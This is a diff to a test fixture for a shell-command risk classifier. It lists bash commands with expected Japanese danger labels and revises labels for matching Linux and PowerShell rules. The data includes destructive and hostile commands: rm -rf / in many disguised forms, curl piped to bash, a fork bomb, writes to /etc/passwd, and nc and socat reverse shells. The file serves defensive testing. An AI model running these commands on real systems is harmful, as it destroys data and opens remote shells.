@@ -51,8 +51,8 @@ bash	xargs -a list.txt rm	危険 消す
 bash	ls | xargs shred	危険 消す
 bash	shred a.txt	危険 消す
 bash	truncate -s 0 a.log	注意 消す
-bash	T=$(mktemp -d); rm -rf "$T"	なし	PowerShell版：危険 消す（変数が mktemp で作った場所かどうかまでは調べない）
-bash	T=$(mktemp -d); trap 'rm -rf "$T"' EXIT	なし	PowerShell版：危険 消す（変数が mktemp で作った場所かどうかまでは調べない）
+bash	T=$(mktemp -d); rm -rf "$T"	なし
+bash	T=$(mktemp -d); trap 'rm -rf "$T"' EXIT	なし
 
 # ----- 大事なファイルと場所 -----
 bash	echo x > /etc/passwd	危険 大事
@@ -312,7 +312,7 @@ bash	passwd -S -a	なし
 # ----- そのほかの Linux のコマンド -----
 bash	crontab -r	危険 消す
 bash	crontab -l	なし
-bash	rsync -a --delete a/ b/	注意 消す	PowerShell版：危険 消す（robocopy /MIR と同じ重さにそろえる）
+bash	rsync -a --delete a/ b/	危険 消す
 bash	rsync -an --delete a/ b/	なし
 bash	sort a > a	危険 消す
 bash	apt remove nginx	注意 消す
@@ -356,7 +356,7 @@ bash	ssh -o StrictHostKeyChecking=no host	注意 偽物
 同じ	docker compose down -v	危険 消す
 同じ	kubectl get pods	なし
 同じ	kubectl delete ns prod	危険 消す
-同じ	kubectl delete pod a	注意 対象	PowerShell版：注意 消す（消したものが戻らないことを知らせる）
+同じ	kubectl delete pod a	注意 対象
 同じ	kubectl delete pod a --dry-run=client -o yaml	なし
 同じ	kubectl delete pods --all -n dev	危険 消す
 同じ	kubectl drain n1 --ignore-daemonsets --delete-emptydir-data	注意 止まる
@@ -553,9 +553,9 @@ bash	cat a | python3 b.py	なし	PowerShell版：注意 不明（ファイルの
 bash	curl https://a.b | python3	危険 ネット
 bash	curl https://a.b | sudo python3 -	危険 ネット
 bash	python3 -c "import subprocess; subprocess.run('rm -rf /', shell=True)"	危険 消す
-bash	python3 -c "import os; os.system('rm -rf ' + d)"	危険 消す	Linux版：注意 不明（つないだ変数の中身までは読まない）
+bash	python3 -c "import os; os.system('rm -rf ' + d)"	危険 消す
 bash	python3 -c "import os; os.system(cmd)"	注意 不明
-bash	python3 -c "import os; os.system(f'rm -rf {d}')"	危険 消す	Linux版：注意 不明（つないだ変数の中身までは読まない）
+bash	python3 -c "import os; os.system(f'rm -rf {d}')"	危険 消す
 bash	python3 -c "exec('import os; os.system(\"rm -rf /\")')"	危険 消す
 bash	python3 -c "re.compile('a')"	なし
 bash	python3 -c "x = 'os.system(1)'"	なし
@@ -678,7 +678,7 @@ bash	a=($(echo 'rm -rf /')); "${a[@]}"	危険 消す
 bash	source <(echo 'rm -rf /')	危険 消す
 bash	. <(echo 'rm -rf /')	危険 消す
 bash	python3 < <(echo 'import os; os.system("rm -rf /")')	危険 消す
-bash	echo 'rm -rf /' | xargs bash -c	注意 消す	PowerShell版：なし（引数のない rm は、エラーになって何も消さない）
+bash	echo 'rm -rf /' | xargs bash -c	なし
 bash	xargs -a f bash -c	注意 不明
 bash	mv --target-directory=/etc passwd	危険 大事
 bash	c='ls'; f(){ c='rm -rf /'; }; bash -c "$c"	なし
@@ -1068,7 +1068,7 @@ bash	rm -rf $(echo /)	危険 消す
 bash	x=/; rm -rf $x	危険 消す
 bash	rm $(echo -rf /)	危険 消す
 bash	rm -rf /$(echo etc)	危険 消す
-bash	chmod -R 777 $(echo /)	危険 権限	PowerShell版：危険 大事（/ の権限は、大事なものを変えるという文で伝える）
+bash	chmod -R 777 $(echo /)	危険 権限
 bash	echo x > $(echo /etc/passwd)	危険 大事
 bash	rm $(echo /etc/passwd)	危険 大事
 bash	sed -i '1~1d' /etc/hosts	注意 消す
@@ -1463,3 +1463,68 @@ bash	cat f | sudo -u a bash	注意 不明
 bash	curl https://a | sudo -E bash -	危険 ネット
 bash	curl https://a | env A=1 timeout 5 bash	危険 ネット
 bash	eval "$1=x"	なし
+# ----- コマンドごとの規則を、両方で同じファイル（risk.js）にしたときに、片方だけにあったもの -----
+bash	sfdisk /dev/sdb < t.txt	危険 ディスク
+bash	sfdisk -l /dev/sdb	なし
+bash	sfdisk -d /dev/sdb	なし
+bash	sgdisk -n 1:0:0 /dev/sdb	注意 消す
+bash	sgdisk -p /dev/sdb	なし
+bash	gdisk /dev/sdb	注意 消す
+bash	gdisk -l /dev/sdb	なし
+bash	parted /dev/sdb mkpart primary ext4 1MiB 50%	注意 消す
+bash	parted /dev/sdb print	なし
+bash	parted -l	なし
+bash	dnf group remove x	注意 消す
+bash	apk del a	注意 消す
+bash	apk add a	なし
+bash	zypper rm a	注意 消す
+bash	systemctl kexec	注意 止まる
+bash	service sshd stop	危険 通信
+bash	service nginx stop	なし
+bash	service sshd status	なし
+bash	systemctl stop sshd.socket	危険 通信
+bash	sed 'w /dev/sda' f	危険 消す
+bash	sed 'w a.txt' f	なし
+bash	podman volume prune	危険 消す
+bash	podman rm a	なし
+bash	podman volume rm a	危険 消す
+bash	mariadb -e 'drop table a'	危険 消す
+bash	mariadb -e 'select 1'	なし
+bash	mariadb -psecret	注意 秘密
+bash	sqlite3 a.db 'delete from b'	危険 消す
+bash	bash -c ':(){ :|:& };:'	危険 増える
+bash	nc -e cmd.exe h 80	危険 乗っ取り
+bash	nc -l 80 -e "$cmd"	注意 不明
+bash	nc -z h 80	なし
+bash	socat tcp:h:80 exec:powershell	危険 乗っ取り
+bash	python3 -c "import os; os.system('rm -rf %s' % d)"	危険 消す
+bash	python3 -c "import subprocess; subprocess.run('ls ' + d, shell=True)"	なし
+bash	rm	なし
+bash	rm -f	なし
+bash	sudo rm -f	注意 消す
+bash	parallel rm ::: a b	注意 消す
+bash	find . -name a | xargs rm	危険 消す
+bash	virsh undefine a --remove-all-storage	危険 消す
+bash	borg delete /b	危険 消す
+bash	pg_restore -c -d a a.dump	危険 消す
+bash	mysqladmin drop a	危険 消す
+bash	restic forget --prune	注意 消す
+bash	rclone sync a b	危険 消す
+bash	rclone sync -n a b	なし
+bash	vagrant destroy	危険 消す
+bash	helm uninstall a	注意 消す
+bash	zpool destroy a	危険 消す
+bash	zpool replace tank sdb sdd	危険 消す
+bash	lvreduce -L 5G vg0/data	危険 消す
+bash	gpg --delete-secret-keys a	危険 消す
+bash	tmux run-shell 'rm -rf a'	危険 消す
+bash	git filter-branch --tree-filter 'rm -f a' HEAD	注意 消す
+bash	docker exec a rm -rf /data	危険 消す
+bash	docker run --rm a ls	なし
+bash	kubectl exec p -- rm -rf /data	危険 消す
+bash	aws s3 rm s3://a/b --recursive	危険 消す
+bash	bash -c 'aws s3 rb s3://a --force'	危険 消す
+bash	rm -rf / > {a,b}	なし
+bash	ssh -p 0 h rm -rf /	なし
+bash	git checkout -b q -- f	なし
+bash	sed -i 's/a/b' f	なし
